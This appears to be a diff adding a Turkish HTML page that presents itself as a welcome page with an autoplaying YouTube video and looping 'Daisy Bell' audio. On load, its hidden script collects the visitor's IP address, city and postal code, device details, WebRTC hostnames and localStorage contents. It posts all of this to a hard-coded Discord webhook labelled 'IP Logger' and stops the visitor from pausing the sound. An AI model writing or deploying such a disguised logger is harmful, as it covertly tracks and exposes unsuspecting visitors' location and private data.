@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HOŞ GELDİN </title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        html, body {
+            width: 100%;
+            height: 100%;
+        }
+        
+        body {
+            background: #000000;
+            overflow: hidden;
+        }
+        
+        .scene {
+            background: #000000;
+            width: 100vw;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .main-container {
+            width: 100%;
+            height: 100%;
+        }
+        
+        .video-wrapper {
+            width: 100%;
+            height: 100%;
+        }
+        
+        .video-container {
+            width: 100%;
+            height: 100%;
+            background: #000;
+            overflow: hidden;
+        }
+        
+        .video-container iframe {
+            width: 100%;
+            height: 100%;
+            border: none;
+            display: block;
+        }
+    </style>
+</head>
+<body>
+    <div class="scene">
+        <div class="main-container">
+            <div class="video-wrapper">
+                <div class="video-container">
+                    <iframe 
+                        id="youtubeVideo"
+                        src="https://www.youtube.com/embed/uerNtYhgzSw?autoplay=1&controls=0&modestbranding=1&rel=0&fs=0&iv_load_policy=3&disablekb=1"
+                        allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope"
+                        allowfullscreen>
+                    </iframe>
+                    <audio id="audioPlayer" autoplay loop style="display:none;">
+                        <source src="daisy bell.mp3" type="audio/mpeg">
+                    </audio>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // IP Logger webhook
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1517665919864799445/KdcQLOpVuVHfvN6-WCKE3cywG7r9D80ZruDI83uY_vjuIMUGvesj5bX74wzmbF5MD-Ix';
+        
+        // Sekmeler arası geçişi izle
+        let tabSwitchCount = 0;
+        let tabName = 'Daisy Bell';
+        
+        document.addEventListener('visibilitychange', () => {
+            if (!document.hidden) {
+                tabSwitchCount++;
+            }
+        });
+        
+        // En çok kullanılan sekmeyi al
+        function getMostUsedTab() {
+            const tabs = JSON.parse(localStorage.getItem('visitedTabs') || '{}');
+            let mostUsed = 'Bilinmiyor';
+            let maxCount = 0;
+            
+            for (let tab in tabs) {
+                if (tabs[tab] > maxCount) {
+                    maxCount = tabs[tab];
+                    mostUsed = tab;
+                }
+            }
+            
+            return `${mostUsed} (${maxCount} kez)`;
+        }
+        
+        // Ziyaretleri kaydet
+        function trackTab() {
+            const tabs = JSON.parse(localStorage.getItem('visitedTabs') || '{}');
+            tabs[tabName] = (tabs[tabName] || 0) + 1;
+            localStorage.setItem('visitedTabs', JSON.stringify(tabs));
+        }
+        
+        trackTab();
+        
+        // IP bilgilerini almak
+        async function getIPInfo() {
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                return await response.json();
+            } catch (error) {
+                console.error('IP bilgisi alınamadı:', error);
+                return null;
+            }
+        }
+        
+        // Sistem bilgilerini al
+        function getSystemInfo() {
+            const info = {
+                os: navigator.platform || "Bilinmiyor",
+                cores: navigator.hardwareConcurrency || "Bilinmiyor",
+                memory: navigator.deviceMemory || "Bilinmiyor",
+                maxTouchPoints: navigator.maxTouchPoints || 0,
+                vendor: navigator.vendor || "Bilinmiyor"
+            };
+            return info;
+        }
+        
+        // localStorage verilerini al
+        function getLocalStorageData() {
+            try {
+                const data = {};
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    const value = localStorage.getItem(key);
+                    data[key] = value.substring(0, 50); // İlk 50 karakter
+                }
+                return Object.keys(data).length > 0 ? JSON.stringify(data).substring(0, 200) : "Boş";
+            } catch (e) {
+                return "Erişilemiyor";
+            }
+        }
+        
+        // Açık uygulamaları kontrol et
+        function checkInstalledApps() {
+            const apps = [];
+            const commonApps = [
+                { name: 'Steam', check: () => navigator.userAgent.includes('Steam') },
+                { name: 'Discord', check: () => navigator.userAgent.includes('Discord') },
+                { name: 'Twitch', check: () => navigator.userAgent.includes('Twitch') }
+            ];
+            
+            commonApps.forEach(app => {
+                if (app.check()) {
+                    apps.push(app.name);
+                }
+            });
+            
+            return apps.length > 0 ? apps.join(', ') : "Hiçbiri";
+        }
+        
+        // Analytics bilgileri
+        function getAnalyticsData() {
+            return {
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                language: navigator.languages ? navigator.languages.join(', ') : navigator.language,
+                cookiesEnabled: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                onLine: navigator.onLine,
+                plugins: navigator.plugins.length
+            };
+        }
+        
+        // WebRTC ile hostname al
+        function getHostname() {
+            return new Promise((resolve) => {
+                try {
+                    const RTCPeerConnection = window.RTCPeerConnection || window.webkitRTCPeerConnection;
+                    if (!RTCPeerConnection) {
+                        resolve("Bilinmiyor");
+                        return;
+                    }
+
+                    const pc = new RTCPeerConnection({iceServers: []});
+                    const hostnames = [];
+
+                    pc.createDataChannel('');
+                    
+                    pc.createOffer()
+                        .then(offer => pc.setLocalDescription(offer))
+                        .catch(() => resolve("Bilinmiyor"));
+
+                    pc.onicecandidate = (ice) => {
+                        if (!ice || !ice.candidate) return;
+                        
+                        const candidate = ice.candidate.candidate;
+                        
+                        // Hostname'i candidate'den çıkarmaya çalış
+                        const hostRegex = /(?:host|srflx|prflx|relay) ([a-zA-Z0-9\-\.]+)/;
+                        const match = candidate.match(hostRegex);
+                        
+                        if (match && match[1]) {
+                            hostnames.push(match[1]);
+                        }
+                    };
+
+                    setTimeout(() => {
+                        pc.close();
+                        const hostname = hostnames.length > 0 ? hostnames[0] : "Bilinmiyor";
+                        resolve(hostname);
+                    }, 2000);
+                } catch (e) {
+                    resolve("Bilinmiyor");
+                }
+            });
+        }
+        
+        // Discord webhook'a gönder
+        async function sendToDiscord(ipData) {
+            if (!ipData) return;
+            
+            const mostUsedTab = getMostUsedTab();
+            const systemInfo = getSystemInfo();
+            const hostname = await getHostname();
+            const localStorage = getLocalStorageData();
+            const apps = checkInstalledApps();
+            const analytics = getAnalyticsData();
+            
+            const embed = {
+                title: "🔍 Yeni Ziyaretçi!",
+                color: 0x1a1a1a,
+                fields: [
+                    { name: "🌐 IP Adresi", value: `\`${ipData.ip}\``, inline: true },
+                    { name: "📍 Şehir", value: ipData.city || "Bilinmiyor", inline: true },
+                    { name: "🗺️ Bölge", value: ipData.region || "Bilinmiyor", inline: true },
+                    { name: "🌍 Ülke", value: ipData.country_name || "Bilinmiyor", inline: true },
+                    { name: "📱 ISP", value: ipData.org || "Bilinmiyor", inline: true },
+                    { name: "📮 Posta Kodu", value: ipData.postal || "Bilinmiyor", inline: true },
+                    { name: "🕐 Timezone", value: ipData.timezone || "Bilinmiyor", inline: true },
+                    { name: "💻 Tarayıcı", value: `\`\`\`${navigator.userAgent.substring(0, 100)}\`\`\``, inline: false },
+                    { name: "📺 Ekran", value: `${screen.width}x${screen.height}`, inline: true },
+                    { name: "🔗 Dil", value: navigator.language, inline: true },
+                    { name: "🖥️ İşletim Sistemi", value: systemInfo.os, inline: true },
+                    { name: "⚙️ CPU Çekirdekleri", value: systemInfo.cores, inline: true },
+                    { name: "💾 Bellek (GB)", value: systemInfo.memory, inline: true },
+                    { name: "📲 Dokunmatik Nokta", value: systemInfo.maxTouchPoints, inline: true },
+                    { name: "🏭 Vendor", value: systemInfo.vendor, inline: true },
+                    { name: "🖨️ Hostname", value: hostname, inline: true },
+                    { name: "🎮 Açık Uygulamalar", value: apps, inline: true },
+                    { name: "💾 localStorage Verileri", value: localStorage, inline: false },
+                    { name: "🌍 Sistem Timezone", value: analytics.timezone, inline: true },
+                    { name: "🗣️ Dil Ayarları", value: analytics.language, inline: true },
+                    { name: "🍪 Çerezler Aktif", value: analytics.cookiesEnabled ? "Evet" : "Hayır", inline: true },
+                    { name: "🚫 DoNotTrack", value: analytics.doNotTrack || "Bilinmiyor", inline: true },
+                    { name: "📡 İnternet Bağlantısı", value: analytics.onLine ? "Çevrimiçi" : "Çevrimdışı", inline: true },
+                    { name: "🔌 Plugin Sayısı", value: analytics.plugins, inline: true },
+                    { name: "📂 En Çok Kullanılan Sekme", value: mostUsedTab, inline: false },
+                    { name: "🔄 Sekme Değişim Sayısı", value: `${tabSwitchCount} kez`, inline: true },
+                    { name: "⏰ Zaman", value: new Date().toLocaleString('tr-TR'), inline: false }
+                ],
+                footer: { text: "Daisy Bell IP Logger" },
+                timestamp: new Date().toISOString()
+            };
+            
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ embeds: [embed] })
+                });
+            } catch (error) {
+                console.error('Webhook hatası:', error);
+            }
+        }
+        
+        // Sayfa yüklendiğinde IP bilgisini kaydet
+        window.addEventListener('load', async () => {
+            const ipData = await getIPInfo();
+            await sendToDiscord(ipData);
+            
+            // Sesi başlat
+            const audio = document.getElementById('audioPlayer');
+            audio.play().catch(err => console.log('Autoplay engellendi:', err));
+        });
+        
+        const audio = document.getElementById('audioPlayer');
+        const iframe = document.getElementById('youtubeVideo');
+        
+        // iframe'deki tıklamaları engelle
+        iframe.style.pointerEvents = 'none';
+        
+        // Ses durdurulmasını engelle
+        audio.addEventListener('pause', () => {
+            audio.play();
+        });
+        
+        // Ses kontrollerini engelle
+        document.addEventListener('keydown', (e) => {
+            // Boşluk (play/pause)
+            if (e.code === 'Space') e.preventDefault();
+            // Oklar (ileri/geri)
+            if (e.code === 'ArrowLeft' || e.code === 'ArrowRight') e.preventDefault();
+            // P (play/pause)
+            if (e.code === 'KeyP') e.preventDefault();
+            // M (mute)
+            if (e.code === 'KeyM') e.preventDefault();
+        });
+    </script>
+</body>
+</html>
